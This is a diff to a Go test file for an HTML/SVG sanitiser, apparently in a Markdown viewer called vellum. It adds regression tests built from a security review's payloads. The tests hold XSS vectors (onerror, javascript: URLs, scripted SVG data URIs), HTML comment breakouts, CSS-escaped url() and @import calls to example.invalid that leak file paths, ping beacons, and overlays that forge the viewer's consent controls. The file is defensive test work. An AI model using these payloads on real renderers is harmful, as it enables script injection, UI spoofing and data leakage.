@@ -7,13 +7,15 @@ import (
 	"strings"
 	"testing"
 
+	"github.com/marcelocantos/vellum/internal/rasterfit"
 	"golang.org/x/net/html"
 )
 
 // activeContent lists what a browser would run, load as a separate
-// document, or use to redirect the page's URLs, found by parsing out.
-// Inside a document's <svg> the drawing's own elements, its <style> and
-// its style attributes are expected; what can run is not.
+// document, restyle the viewer, or use to redirect the page's URLs,
+// found by parsing out. A document's <svg> may keep its drawing; a
+// stylesheet, an overlay style, a viewer id, or a link to another
+// document may not.
 func activeContent(t *testing.T, out string) []string {
 	t.Helper()
 	nodes, err := html.ParseFragment(strings.NewReader(out), bodyContext)
@@ -33,8 +35,10 @@ func activeContent(t *testing.T, out string) []string {
 				"math", "form", "template", "noscript", "textarea", "button", "select",
 				"handler", "listener", "discard":
 				found = append(found, "<"+n.Data+">")
-			case "style", "svg", "foreignobject":
-				if !inSVG || (name == "style" && n.Namespace == "") {
+			case "style":
+				found = append(found, "<style>")
+			case "svg", "foreignobject":
+				if !inSVG {
 					found = append(found, "<"+n.Data+">")
 				}
 			case "input":
@@ -54,15 +58,31 @@ func activeContent(t *testing.T, out string) []string {
 				switch {
 				case strings.HasPrefix(key, "on"):
 					found = append(found, key+"=")
-				case key == "style" && inSVG:
-				case key == "href" || key == "src" || key == "cite" || key == "action" ||
+				case key == "ping":
+					found = append(found, key)
+				case isVellumData(key):
+					// Density and author-sizing on an HTML img are notes
+					// the sanitiser records. A control, or the same names
+					// on any other element, is still a document forging one.
+					if !inSVG && strings.EqualFold(n.Data, "img") &&
+						(key == rasterfit.DensityAttr || key == rasterfit.AuthorSizedAttr) {
+						break
+					}
+					found = append(found, key)
+				case key == "id" && reservedID(a.Val):
+					found = append(found, "id="+a.Val)
+				case key == "href" || strings.HasSuffix(key, ":href") || key == "src" || key == "cite" || key == "action" ||
 					key == "formaction" || key == "srcset" || key == "background" || key == "data":
 					v := strings.ToLower(strings.Join(strings.FieldsFunc(a.Val, func(r rune) bool { return r <= ' ' }), ""))
 					if strings.HasPrefix(v, "javascript:") || strings.HasPrefix(v, "vbscript:") ||
-						(strings.HasPrefix(v, "data:") && !strings.HasPrefix(v, "data:image/")) {
+						(strings.HasPrefix(v, "data:") && !strings.HasPrefix(v, "data:image/")) ||
+						strings.Contains(v, "data:image/svg") {
 						found = append(found, key+"="+a.Val)
 					}
-					if key == "srcset" || key == "action" || key == "formaction" || key == "background" || key == "data" {
+					if inSVG && strings.EqualFold(n.Data, "use") && (key == "href" || strings.HasSuffix(key, ":href")) && !fragmentOnly(a.Val) {
+						found = append(found, "use href="+a.Val)
+					}
+					if key == "srcset" || key == "action" || key == "formaction" || key == "background" || key == "data" || key == "ping" {
 						found = append(found, key+"=")
 					}
 				case key == "style" && a.Val != "" && !strings.HasPrefix(a.Val, "text-align:"):
@@ -196,6 +216,8 @@ func TestDocument_KeepsDocumentMarkup(t *testing.T) {
 			`<img src="pic.png" alt="alt em" title="title" width="40"/><img src="data:image/png;base64,iVBOR" alt=""/>`},
 		{"details", `<details open><summary>S</summary><p>body</p></details>`, `<details open=""><summary>S</summary><p>body</p></details>`},
 		{"placeholder comment", `<p><!--MATH:0--></p>`, `<p><!--MATH:0--></p>`},
+		{"multiline placeholder", "<!--MERMAID:2\n\n-->", "<!--MERMAID:2\n\n-->"},
+		{"toc hint", `<!-- vellum:toc -->`, `<!-- vellum:toc -->`},
 		{"unknown element unwrapped", `<center><font color="red">kept text</font></center>`, `kept text`},
 		{"entities stay escaped", `<p>&lt;script&gt;alert(1)&lt;/script&gt;</p>`, `<p>&lt;script&gt;alert(1)&lt;/script&gt;</p>`},
 		{"kbd sup sub br", `<kbd>⌘</kbd>x<sup>2</sup><sub>i</sub><br>`, `<kbd>⌘</kbd>x<sup>2</sup><sub>i</sub><br/>`},
@@ -210,8 +232,99 @@ func TestDocument_KeepsDocumentMarkup(t *testing.T) {
 	}
 }
 
+// Payloads from the T62 review: a document must not keep SVG stylesheets,
+// overlay styles, forged viewer controls, ping, shadowing ids, or a
+// <use> that loads another document.
+func TestDocument_BlocksReviewPayloads(t *testing.T) {
+	const useData = `data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg'><script>alert(1)</script></svg>`
+	cases := []struct {
+		name string
+		in   string
+		bad  []string
+	}{
+		{
+			"svg style element",
+			`<svg><style>@import url("https://example.invalid/s.css"); .vellum-toolbar{display:none!important} .vellum-chrome[data-source^="/Users/a"]{background:url("https://example.invalid/p")}</style></svg>`,
+			[]string{"<style", "@import", "vellum-toolbar", "example.invalid"},
+		},
+		{
+			"svg style attribute overlay",
+			`<svg style="position:fixed;inset:0;width:100vw;height:100vh;z-index:99999"></svg>`,
+			[]string{"position", "z-index", "100vw"},
+		},
+		{
+			"foreignObject style attribute",
+			`<svg><foreignObject><div style="position:fixed;inset:0;z-index:99999"></div></foreignObject></svg>`,
+			[]string{"position", "z-index"},
+		},
+		{
+			"forged data-vellum on svg",
+			`<svg data-vellum="consent-always" width="100" height="40"><rect width="100" height="40"/></svg>`,
+			[]string{"data-vellum"},
+		},
+		{
+			"forged data-vellum in foreignObject",
+			`<svg><foreignObject><div data-vellum="reveal">x</div></foreignObject></svg>`,
+			[]string{"data-vellum"},
+		},
+		{
+			"foreignObject ping",
+			`<svg><foreignObject><a href="#top" ping="/_vellum/reveal?path=/abs/path/doc.md">Read more</a></foreignObject></svg>`,
+			[]string{"ping"},
+		},
+		{
+			"shadowing ids",
+			`<div id="vellum-consent"></div><div id="vellum-editor"></div>`,
+			[]string{"vellum-consent", "vellum-editor"},
+		},
+		{
+			"use loads another document",
+			`<svg><use href="sibling.svg#id"></use><use href="` + useData + `#x"></use></svg>`,
+			[]string{"sibling.svg", "data:image/svg+xml"},
+		},
+		{
+			"svg link to a data document",
+			`<svg><a href="` + useData + `"><text>link</text></a></svg>`,
+			[]string{"data:image/svg+xml"},
+		},
+		{
+			"foreignObject srcset and formaction",
+			`<svg><foreignObject><img srcset="/ok.png 1x, https://example.invalid/x.png 2x" formaction="https://example.invalid/"></foreignObject></svg>`,
+			[]string{"srcset", "formaction", "example.invalid"},
+		},
+		{
+			"smil sets target",
+			`<svg><a href="https://example.com"><set attributeName="target" to="_top"/><text>link</text></a></svg>`,
+			[]string{"_top", `attributename="target"`},
+		},
+		{
+			// CSS Syntax escapes: \75\72\6c( is url(, and u\72 l( is url(
+			// because the space ends the hex escape.
+			"css escape in paint",
+			`<svg width="100" height="40"><rect width="100" height="40" fill="\75\72\6c(sibling.svg#g)" clip-path="u\72 l(sibling.svg#c)"/></svg>`,
+			[]string{"sibling.svg"},
+		},
+		{
+			"css escape in set",
+			`<svg><set attributeName="fill" to="\75\72\6c(sibling.svg#g)"/></svg>`,
+			[]string{"sibling.svg"},
+		},
+	}
+	for _, c := range cases {
+		t.Run(c.name, func(t *testing.T) {
+			out := strings.ToLower(Document(c.in))
+			for _, b := range c.bad {
+				if strings.Contains(out, strings.ToLower(b)) {
+					t.Fatalf("%q survived\nin:  %s\nout: %s", b, c.in, out)
+				}
+			}
+		})
+	}
+}
+
 // A drawing a document writes inline stays a drawing: real SVG, with its
-// text, links, styles, gradients, animation and labels.
+// text, links, gradients, animation and labels. A stylesheet and a style
+// attribute are not part of the drawing; presentation attributes are.
 func TestDocument_KeepsInlineSVG(t *testing.T) {
 	const drawing = `<svg viewBox="0 0 100 40" width="200" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" onload="x()">` +
 		`<style>.a > text { fill: red } </style>` +
@@ -226,15 +339,14 @@ func TestDocument_KeepsInlineSVG(t *testing.T) {
 		`<script>alert(1)</script><!-- note -->` +
 		`</svg>`
 	const want = `<svg viewBox="0 0 100 40" width="200" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">` +
-		`<style>.a &gt; text { fill: red } </style>` +
 		`<defs><linearGradient id="g"><stop offset="0" stop-color="#f00"></stop></linearGradient><clipPath id="c"><rect width="10" height="10"></rect></clipPath></defs>` +
-		`<rect class="a" width="100" height="40" fill="url(#g)" style="stroke:blue" clip-path="url(#c)"></rect>` +
+		`<rect class="a" width="100" height="40" fill="url(#g)" clip-path="url(#c)"></rect>` +
 		`<a xlink:href="https://example.com/p"><text x="5" y="20" font-size="12">Hi &amp; <tspan font-weight="bold">bye</tspan></text></a>` +
 		`<a href="other.md"><text>doc</text></a>` +
 		`<use href="#g"></use><image href="pic.png" width="5" height="5"></image>` +
 		`<circle r="3"><animate attributeName="r" from="1" to="3" dur="1s" repeatCount="indefinite"></animate></circle>` +
 		`<g><animateTransform attributeName="transform" type="rotate" from="0" to="360" dur="2s"></animateTransform></g>` +
-		`<foreignObject x="0" y="0" width="100" height="40"><div xmlns="http://www.w3.org/1999/xhtml" style="display:table-cell;white-space:nowrap"><span class="label">A<br/>B</span></div></foreignObject>` +
+		`<foreignObject x="0" y="0" width="100" height="40"><div xmlns="http://www.w3.org/1999/xhtml"><span class="label">A<br/>B</span></div></foreignObject>` +
 		`</svg>`
 	if got := Document(drawing); got != want {
 		t.Fatalf("a block drawing changed\n got %s\nwant %s", got, want)
@@ -257,6 +369,84 @@ func TestDocument_KeepsInlineSVG(t *testing.T) {
 // an inline size are recorded first, as numbers and an empty attribute,
 // so the fit pass can still see them. A document cannot supply the
 // attributes itself.
+// Comment breakouts from the T62 review. A document comment is not
+// markup: these stay one comment through the parser, and a later
+// rewrite must not be what keeps them from becoming elements.
+func TestDocument_DropsCommentBreakouts(t *testing.T) {
+	payloads := []struct{ name, in string }{
+		{"base tag closes comment", `<!-- --<base x>><style>.vellum-toolbar{display:none!important} .vellum-chrome[data-source^="/Users/"]{background:url("https://example.invalid/leak")}</style><div data-vellum="consent-always" style="position:fixed;inset:0;z-index:99999"></div><!-- -->`},
+		{"void slash closes comment", `<!-- <br --/><style>.vellum-toolbar{display:none!important}</style><div data-vellum="consent-always" style="position:fixed;inset:0;z-index:99999"></div><a href="#top" ping="/_vellum/reveal?path=/etc/hosts">x</a><img src="plain.png" data-vellum-density="8" data-vellum-author-sized=""><!-- -->`},
+		{"abrupt empty comment", `<!--><style>.vellum-toolbar{display:none!important}</style><div data-vellum="consent-always"></div>-->`},
+		{"abrupt dash comment", `<!---><style>.vellum-toolbar{display:none!important}</style><div data-vellum="consent-always"></div>-->`},
+		{"bang comment close", `<!-- x --!><style>.vellum-toolbar{display:none!important}</style><div data-vellum="consent-always"></div>`},
+		{"unterminated comment", `<!-- <style>.vellum-toolbar{display:none!important}</style><div data-vellum="consent-always"></div>`},
+		{"svg comment breakout", `<svg><!-- <br --/><style>.vellum-toolbar{display:none!important}</style><div data-vellum="consent-always"></div>--></svg>`},
+		{"foreignObject comment breakout", `<svg><foreignObject><!-- --<base x>><style>.vellum-toolbar{display:none!important}</style><div data-vellum="consent-always"></div>--></foreignObject></svg>`},
+		{"processing instruction", `<?xml <base x>><style>.vellum-toolbar{display:none!important}</style><div data-vellum="consent-always"></div>`},
+		{"bogus comment", `<!x <base x>><style>.vellum-toolbar{display:none!important}</style><div data-vellum="consent-always"></div>`},
+		{"non-ascii whitespace toc hint", "<!--\u00a0vellum:toc\u00a0-->"},
+	}
+	for _, p := range payloads {
+		t.Run(p.name, func(t *testing.T) {
+			out := Document(p.in)
+			if found := activeContent(t, out); len(found) > 0 {
+				t.Fatalf("active content survived: %v\nin:  %s\nout: %s", found, p.in, out)
+			}
+			for _, bad := range []string{"<!--", "<style", "<base", "data-vellum", "ping=", "example.invalid"} {
+				if strings.Contains(strings.ToLower(out), bad) {
+					t.Fatalf("%q survived\nin:  %s\nout: %s", bad, p.in, out)
+				}
+			}
+		})
+	}
+	// CDATA inside foreign content (<svg>, <foreignObject>) is parsed as
+	// text and re-rendered with "<" escaped, never as live elements or
+	// comments.
+	for _, p := range []struct{ name, in string }{
+		{"svg cdata", `<svg><![CDATA[ --<base x>><style>.vellum-toolbar{display:none!important}</style><div data-vellum="consent-always"></div> ]]></svg>`},
+		{"foreignObject cdata", `<svg><foreignObject><![CDATA[><style>.vellum-toolbar{display:none!important}</style><div data-vellum="consent-always"></div>]]></foreignObject></svg>`},
+	} {
+		t.Run(p.name, func(t *testing.T) {
+			out := Document(p.in)
+			if found := activeContent(t, out); len(found) > 0 {
+				t.Fatalf("active content survived: %v\nin:  %s\nout: %s", found, p.in, out)
+			}
+			for _, bad := range []string{"<!--", "<![cdata[", "<style", "<base", "<div"} {
+				if strings.Contains(strings.ToLower(out), bad) {
+					t.Fatalf("%q survived\nin:  %s\nout: %s", bad, p.in, out)
+				}
+			}
+		})
+	}
+}
+
+func TestActiveContent_AllowsImageFitHints(t *testing.T) {
+	density := Document(`<img src="a.png" srcset="a.png 2x">`)
+	if !strings.Contains(density, `data-vellum-density="2"`) {
+		t.Fatalf("density was not recorded: %s", density)
+	}
+	if found := activeContent(t, density); len(found) > 0 {
+		t.Fatalf("legitimate density flagged: %v\n%s", found, density)
+	}
+	sized := Document(`<img src="b.png" style="width:10px">`)
+	if !strings.Contains(sized, `data-vellum-author-sized=""`) {
+		t.Fatalf("author size was not recorded: %s", sized)
+	}
+	if found := activeContent(t, sized); len(found) > 0 {
+		t.Fatalf("legitimate author size flagged: %v\n%s", found, sized)
+	}
+	for _, in := range []string{
+		`<img data-vellum="consent-always" src="a.png">`,
+		`<div data-vellum-density="2"></div>`,
+		`<p data-vellum-author-sized=""></p>`,
+		`<svg><foreignObject><img data-vellum-density="2"></foreignObject></svg>`,
+	} {
+		if found := activeContent(t, in); len(found) == 0 {
+			t.Fatalf("expected %s to be flagged", in)
+		}
+	}
+}
+
 func TestDocument_RecordsImageFitHints(t *testing.T) {
 	out := Document(
 		`<img src="small.png" alt="responsive" srcset="small.png 2x">` +
@@ -311,9 +501,79 @@ func TestDocument_RecordsImageFitHints(t *testing.T) {
 	}
 }
 
+func TestRendered_BlocksReviewPayloads(t *testing.T) {
+	cases := []struct {
+		name, in string
+		bad      []string
+	}{
+		{"noscript", `<noscript><p title="</noscript><img src=x onerror=alert(1)>"></noscript>`, []string{"<noscript", "<img"}},
+		{"math", `<math><mi>x</mi></math>`, []string{"<math"}},
+		{"target", `<a href="https://example.com" target="_top">x</a>`, []string{"target", "_top"}},
+		{"input", `<input type="checkbox" data-task-index="0">`, []string{"<input", "data-task"}},
+		{"style import", `<svg><style>@import url("https://example.invalid/s.css"); .a{fill:red}</style></svg>`, []string{"@import", "example.invalid"}},
+		{"use other document", `<svg><use href="sibling.svg#id"></use></svg>`, []string{"sibling.svg"}},
+		{"rendered comment", `<svg><!-- --<base x>><style>.vellum-toolbar{display:none}</style> --><rect width="5" height="5"/></svg>`, []string{"<!--", "<base", "vellum-toolbar"}},
+		{"rendered clipboard comment", `<span><!-- -- data-source-line="1">><div data-vellum="consent-always"></div> -->ok</span>`, []string{"<!--", "data-source-line", "data-vellum"}},
+		{
+			"themeCSS",
+			`<svg><style>.vellum-toolbar{display:none!important} #vellum-consent{display:block!important;position:fixed;inset:0;opacity:0;z-index:99999} [data-vellum="consent-always"]{position:fixed;inset:0;width:100vw;height:100vh}</style></svg>`,
+			[]string{"vellum-toolbar", "vellum-consent", "consent-always", "position:fixed", "data-vellum"},
+		},
+		{
+			// @\69 mport is @import; \75\72\6c( is url(.
+			"css escape in style",
+			`<svg><style>@\69 mport "/sibling.css"; .vellum-chrome[data-source^="/Users/"]{background:\75\72\6c("https://example.invalid/p")}</style></svg>`,
+			[]string{"@import", "sibling.css", "example.invalid", "vellum-chrome", `\69`, `\75`},
+		},
+		{
+			"css escape in style attribute",
+			`<div style="background:\75\72\6c(https://example.invalid/p)"></div>`,
+			[]string{"example.invalid", `\75`},
+		},
+	}
+	for _, c := range cases {
+		t.Run(c.name, func(t *testing.T) {
+			out := strings.ToLower(Rendered(c.in))
+			for _, b := range c.bad {
+				if strings.Contains(out, strings.ToLower(b)) {
+					t.Fatalf("%q survived:\n%s", b, out)
+				}
+			}
+		})
+	}
+	kept := Rendered(`<svg id="diagram"><style>.a{fill:red}</style><rect class="a" width="5" height="5"></rect></svg>`)
+	if !strings.Contains(kept, `fill:red`) || !strings.Contains(kept, `<rect`) {
+		t.Fatalf("a renderer stylesheet was dropped:\n%s", kept)
+	}
+}
+
+// A fragment paint reference stays a fragment when it is written with CSS
+// escapes. KaTeX's own markup and a Mermaid theme's selectors and colours
+// are renderer output and must come through unchanged in substance.
+func TestRendered_KeepsThemeKaTeXAndFragmentPaint(t *testing.T) {
+	drawing := Document(`<svg><rect fill="\75\72\6c(\23g)" clip-path="url(#c)"/></svg>`)
+	if !strings.Contains(drawing, `fill=`) || !strings.Contains(drawing, `clip-path="url(#c)"`) {
+		t.Fatalf("a fragment paint reference was dropped:\n%s", drawing)
+	}
+	if strings.Contains(drawing, "sibling") {
+		t.Fatalf("fragment check kept a foreign reference:\n%s", drawing)
+	}
+
+	theme := `<svg id="mmd-abc"><style>#mmd-abc{font-family:"trebuchet ms",verdana,arial,sans-serif;font-size:16px;fill:#333}#mmd-abc .node rect{fill:#cde498;stroke:#13540c}#mmd-abc .edge-pattern-dotted{stroke-dasharray:2}@keyframes dash{to{stroke-dashoffset:0}}</style><g class="node"><rect fill="#cde498"></rect></g></svg>`
+	gotTheme := Rendered(theme)
+	for _, want := range []string{"#cde498", "trebuchet ms", "stroke-dasharray:2", `class="node"`} {
+		if !strings.Contains(gotTheme, want) {
+			t.Fatalf("mermaid theme CSS lost %q:\n%s", want, gotTheme)
+		}
+	}
+	katex := `<span class="katex"><span class="katex-html" aria-hidden="true"><span class="base"><span class="strut" style="height:0.6644em;"></span><span class="mord mathnormal">x</span></span></span></span>`
+	if got := Rendered(katex); got != katex {
+		t.Fatalf("KaTeX markup changed:\n got %s\nwant %s", got, katex)
+	}
+}
 func TestRendered_StripsActiveContentKeepsDrawing(t *testing.T) {
-	svg := `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 10 10" onload="alert(1)">` +
-		`<style>#m .node rect{fill:#eee} a > b {}</style>` +
+	svg := `<svg id="m" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 10 10" onload="alert(1)">` +
+		`<style>#m .node rect{fill:#eee} a > b {fill:blue}</style>` +
 		`<script>alert(1)</script>` +
 		`<g class="node"><rect width="5" height="5"/><foreignObject><div onclick="alert(1)"><span class="nodeLabel">A</span></div></foreignObject></g>` +
 		`<a xlink:href="javascript:alert(1)"><text>x</text></a>` +
@@ -327,7 +587,7 @@ func TestRendered_StripsActiveContentKeepsDrawing(t *testing.T) {
 			t.Fatalf("%s survived:\n%s", bad, out)
 		}
 	}
-	for _, good := range []string{`viewBox="0 0 10 10"`, `<foreignObject>`, `class="nodeLabel"`, `a &gt; b`, `href="#frag"`, `href="data:image/png;base64,iVBOR"`} {
+	for _, good := range []string{`viewBox="0 0 10 10"`, `<foreignObject>`, `class="nodeLabel"`, `:is(a&gt;b){fill:blue;}`, `href="#frag"`, `href="data:image/png;base64,iVBOR"`} {
 		if !strings.Contains(out, good) {
 			t.Fatalf("%s lost:\n%s", good, out)
 		}
@@ -335,6 +595,28 @@ func TestRendered_StripsActiveContentKeepsDrawing(t *testing.T) {
 	katex := `<span class="katex"><span class="katex-html" aria-hidden="true"><span class="base"><span class="strut" style="height:0.6644em;"></span><span class="mord mathnormal">x</span></span></span></span>`
 	if got := Rendered(katex); got != katex {
 		t.Fatalf("KaTeX markup changed:\n got %s\nwant %s", got, katex)
+	}
+}
+
+func TestRendered_StylesHaveDiagramSubjects(t *testing.T) {
+	const fragment = `<svg id="sample"><style>rect, circle { fill:rgb(1, 2, 3); stroke:url(#paint) }</style><rect/></svg>`
+	out := Rendered(fragment)
+	const scoped = `:where(svg#sample,svg#sample *):is(rect,circle){fill:rgb(1,2,3);stroke:url(#paint);}`
+	if !strings.Contains(out, scoped) {
+		t.Fatalf("stylesheet lacks its diagram scope: %s", out)
+	}
+	if again := Rendered(out); again != out {
+		t.Fatalf("rescrubbing a fragment changed its stylesheet: %s", again)
+	}
+}
+
+func TestRendered_KeepsKaTeXFractionOffsets(t *testing.T) {
+	const box = `<span class="vlist"><span style="top:-3.23em;"><span class="frac-line" style="border-bottom-width:0.04em;"></span></span></span>`
+	for _, class := range []string{"katex", "katex-display"} {
+		fragment := `<span class="` + class + `">` + box + `</span>`
+		if got := Rendered(fragment); got != fragment {
+			t.Fatalf("%s fraction styles changed: %s", class, got)
+		}
 	}
 }
 
@@ -352,6 +634,8 @@ func FuzzDocument(f *testing.F) {
 		`<p>a <svg><set attributeName="href" to="javascript:alert(1)"/></svg> b</p><math><mi>x</mi></math>`,
 		`<svg><a href="javascript:alert(1)"><animate attributeName=href /></a><script>alert(1)</script></svg>`,
 		`<table><svg><tr><td><svg><p><style><!--</style><img src onerror=alert(1)>--></style>`,
+		`<img style="width:10px">`,
+		`<img src="a.png" srcset="a.png 2x">`,
 	} {
 		f.Add(seed)
 	}
